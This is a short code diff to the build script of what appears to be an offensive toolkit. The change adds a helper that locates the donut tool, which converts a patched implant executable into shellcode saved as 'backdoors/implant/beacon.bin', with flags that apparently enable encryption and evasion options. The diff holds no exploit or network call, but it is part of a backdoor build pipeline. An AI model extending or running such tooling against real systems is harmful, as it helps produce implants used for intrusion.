@@ -151,6 +151,13 @@ def patch_implant(cfg: dict) -> bool:
     ok(f"backdoors/implant/implant_patched.exe  ({dest.stat().st_size // 1024} KB)")
     return True
 
+def _find_donut() -> str | None:
+    """Return path to donut binary: tools/donut build > system PATH."""
+    local = ROOT / "tools" / "donut" / "donut"
+    if local.exists():
+        return str(local)
+    return shutil.which("donut")
+
 def donut_implant() -> bool:
     section("Donut → shellcode")
     src = BUILD_DIR / "implant_patched.exe"
@@ -160,8 +167,9 @@ def donut_implant() -> bool:
     IMPLANT_OUT.mkdir(parents=True, exist_ok=True)
     out = IMPLANT_OUT / "beacon.bin"
 
-    if shutil.which("donut"):
-        if run_cmd(["donut", "-i", str(src), "-o", str(out), "-a", "2", "-e", "3", "-b", "1"]):
+    donut_bin = _find_donut()
+    if donut_bin:
+        if run_cmd([donut_bin, "-i", str(src), "-o", str(out), "-a", "2", "-e", "3", "-b", "1"]):
             ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
             return True
         err("donut binary failed.")
